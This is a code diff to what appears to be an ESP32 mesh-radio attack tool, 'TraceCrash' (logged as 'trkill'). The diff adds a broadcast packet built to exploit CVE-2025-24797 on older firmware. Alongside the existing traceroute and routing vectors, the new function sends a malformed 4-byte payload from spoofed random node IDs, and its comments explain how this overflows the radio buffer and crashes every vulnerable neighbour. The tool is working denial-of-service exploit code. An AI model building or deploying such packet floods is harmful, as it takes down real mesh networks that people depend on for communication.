@@ -59,7 +59,8 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   // Crash-vector checkboxes; both unset = traceroute only (the classic).
   vecT_ = cmd.traceroute;
   vecR_ = cmd.routing;
-  if (!vecT_ && !vecR_) vecT_ = true;
+  vecU_ = cmd.union_overflow;
+  if (!vecT_ && !vecR_ && !vecU_) vecT_ = true;
   cur_ = 0;
   channel_ = cmd.channel ? (uint8_t)cmd.channel : 0x08;
   keyLen_ = cmd.key.size > sizeof(key_) ? sizeof(key_) : cmd.key.size;
@@ -68,9 +69,10 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   interval_ = cmd.interval_ms ? (int)cmd.interval_ms : 500;
   active_ = true;
   last_ = 0;  // fire on the next tick
-  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s", target_,
+  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s%s%s", target_,
        randomFrom_ ? "random" : "pinned", channel_, count_, interval_,
-       vecT_ ? "traceroute" : "", (vecT_ && vecR_) ? "+" : "", vecR_ ? "routing" : "");
+       vecT_ ? "traceroute" : "", (vecT_ && (vecR_ || vecU_)) ? "+" : "",
+       vecR_ ? "routing" : "", (vecR_ && vecU_) ? "+" : "", vecU_ ? "union" : "");
 }
 
 void TraceCrash::tick() {
@@ -82,10 +84,11 @@ void TraceCrash::tick() {
   // and wedges). Random high-bit id => never 0, never a node it knows.
   uint32_t from = randomFrom_ ? (esp_random() | 0x80000000u) : baseFrom_;
   // Round-robin over the enabled crash vectors, one packet per interval.
-  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0);
+  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0) + (vecU_ ? 1 : 0);
   int pick = cur_++ % n;
   if (vecT_ && pick-- == 0) fireOne(from);
   else if (vecR_ && pick-- == 0) fireRouting(from);
+  else if (vecU_ && pick-- == 0) fireUnionOverflow(from);
   if (count_ > 0 && --count_ == 0) active_ = false;
 }
 
@@ -123,6 +126,30 @@ void TraceCrash::fireRouting(uint32_t from) {
   o.payload = pl;
   o.payloadLen = sizeof(pl);
   o.wantResponse = true;   // triggers the allocReply() assert
+  meshSendPacket(bus_, o);
+}
+
+void TraceCrash::fireUnionOverflow(uint32_t from) {
+  // CVE-2025-24797 (fw < 2.6.2, fixed by dc100e4d3). The plaintext decodes as
+  // Data{portnum=10320} then FAILS on the stray 0xFF: pb_decode writes portnum
+  // into the decoded/encrypted union (overlapping encrypted.size) and returns
+  // false, so which_payload_variant stays encrypted_tag with a corrupted size.
+  // When the victim rebroadcasts, RadioInterface::beginSending does
+  // memcpy(radioBuffer.payload /*240B*/, p->encrypted.bytes, 10320) -> overflow
+  // past the radio buffer (PoC: Alainx277/CVE-2025-24797). Broadcast-only:
+  // the crash is on the victim's own rebroadcast path, so a DM would not do it.
+  // Needs hops so the victim forwards: hop 3/3.
+  static const uint8_t pl[4] = {0x08, 0x90, 0x51, 0xff};  // portnum=10320, stray
+  MeshSendOpts o;
+  o.to = 0xFFFFFFFFu;      // broadcast — every vulnerable neighbor crashes
+  o.from = from;
+  o.channel = channel_;
+  o.key = key_;
+  o.keyLen = keyLen_;
+  o.payload = pl;
+  o.payloadLen = sizeof(pl);
+  o.rawData = true;        // verbatim Data plaintext (malformed on purpose)
+  o.hop = 3;
   meshSendPacket(bus_, o);
 }
 
